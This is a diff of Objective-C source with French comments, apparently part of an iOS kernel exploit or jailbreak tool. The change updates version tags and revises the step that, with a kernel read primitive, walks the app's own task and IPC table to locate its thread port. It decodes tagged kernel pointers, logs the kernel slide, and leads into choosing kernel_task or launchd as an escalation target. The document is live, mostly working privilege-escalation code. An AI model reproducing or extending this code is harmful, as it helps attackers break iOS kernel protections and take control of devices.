@@ -1660,7 +1660,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v147: B1b -- MESURE PURE: les offsets du thread, par NOTRE PROPRE thread.
+    // v148: B1b -- MESURE PURE: les offsets du thread, par NOTRE PROPRE thread.
     //
     // MESURE v145 (tranche 1, SpringBoard) : task_threads = 0x328.  Verification
     // par invariant : le champ a task+0x328 vaut q, et *(q + 8) == task + 0x328.
@@ -1699,7 +1699,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     const uint64_t kThreadLink = 0x418;    // table d'un autre build, a verifier
     const uint64_t kThreadPort = 0x460;    // table d'un autre build, a verifier
 
-    // v147 : hisse AVANT le premier goto.  Une declaration __strong (ARC) ne
+    // v148 : hisse AVANT le premier goto.  Une declaration __strong (ARC) ne
     // peut pas etre sautee par un goto -- c'est l'erreur de build de v144.
     NSString *chunkEnv = [NSProcessInfo.processInfo.environment
         objectForKey:@"KRW_THREAD_CHUNK"];
@@ -1712,7 +1712,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         if (v & kSign39) v |= ~kVA39;
         return v;
     };
-    // v147 : la table IPC est un pointeur ETIQUETE (SMR).  Mesure v146a :
+    // v148 : la table IPC est un pointeur ETIQUETE (SMR).  Mesure v146a :
     // *(space+0x48) = 0xffffffde1ef1a019 -> les 5 bits bas sont une etiquette,
     // pas une adresse.  Le moteur duo applique RCDecodeSMRPointer ; on reprend
     // exactement sa regle (signe mis : on efface 0x1f ; signe absent : on
@@ -1738,7 +1738,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v147 slide=%#llx selfpid=%d thread_name=%u chunk=%ld",
+            @"B1b_SYNC v148 slide=%#llx selfpid=%d thread_name=%u chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, chunk]];
 
         // ===== S1: notre tache -> notre espace IPC -> notre port de thread =====
@@ -1788,13 +1788,32 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             @"ie_object=%#llx ie_bits=%#x ie_next=%#x ie_hash=%#x ie_index=%#x ops=%d",
             task, space, table, (unsigned)selfThreadName, index, entryAddr,
             port, ieBits, ieNext, ieHash, ieIndex, b1bOps]];
-        if (ieIndex != (uint32_t)index) {
+        // v148 : ie_index vaut 0 sur cette entree (mesure v147a), ce n'est donc
+        // PAS un garde fiable.  On verifie a la place que l'entree est vivante
+        // (bit 0x10000, comme le moteur duo) et que le port est bien un port de
+        // controle de thread (IKOT_THREAD_CONTROL = 13 dans le bas d'io_bits).
+        if (!(ieBits & UINT32_C(0x10000))) {
             [self writeRunLog:[NSString stringWithFormat:
-                @"S1 ABORT ie_index=%#x != idx=%#llx", ieIndex, index]];
+                @"S1 ABORT entree IPC non vivante ie_bits=%#x", ieBits]];
             goto b1b_done;
         }
         if (!safe(port) || !safe(port + 0x50)) {
             [self writeRunLog:@"S1 ABORT port non canonique"];
+            goto b1b_done;
+        }
+        uint32_t portBits = 0;
+        if (krw_kreadbuf(port, &portBits, sizeof(portBits)) != KRWStatusOK) {
+            [self writeRunLog:@"S1 ABORT io_bits du port illisible"];
+            goto b1b_done;
+        }
+        b1bOps++;
+        [self writeRunLog:[NSString stringWithFormat:
+            @"S1 port=%#llx io_bits=%#x type=%u ops=%d",
+            port, portBits, (unsigned)(portBits & 0xff), b1bOps]];
+        if ((portBits & 0xffU) != 13) {
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S1 ABORT le port n est pas un port de controle de thread "
+                @"io_bits=%#x", portBits]];
             goto b1b_done;
         }
         uint64_t rawKobj = 0;
@@ -2039,7 +2058,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v147: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v148: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
